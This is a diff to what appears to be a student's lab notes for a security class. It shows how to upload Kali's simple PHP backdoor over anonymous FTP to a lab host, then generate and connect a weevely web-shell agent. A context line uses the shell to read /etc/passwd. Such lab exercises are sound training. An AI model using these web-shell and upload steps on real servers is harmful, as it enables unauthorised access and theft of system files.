@@ -25,8 +25,17 @@ curl 'http://10.0.5.25/upload/simple-backdoor.php?cmd=cat+/etc/passwd'
 ### Deliverable 2.  Investigate weevely (a tool in kali).  Create a php agent that is uniquely named, upload the agent to pippin and carry on a session similar to the one shown in the screenshot.  Provide a screenshot of your session
 * To generate a weevely agent: weevely generate [password] [path for agent to be saved]
 ```
-weevely generate pass /home/champuser/week8/weevelyBackdoor.php
-weevely http://10.0.5.25/upload/weevelyBackdoor.php pass
+cp /usr/share/webshells/php/simple-backdoor.php .
+mv simple-backdoor.php testFile.php
+ftp -i 10.0.5.25 (user=anonymous, no pass)
+ftp> cd upload
+ftp> put testFile.php
+ls
+exit
+
+
+weevely generate pass /home/champuser/week8/simple-backdoor.php
+weevely http://10.0.5.25/upload/simple-backdoor.php pass
 * inside weevly, do the following
 id
 whoami
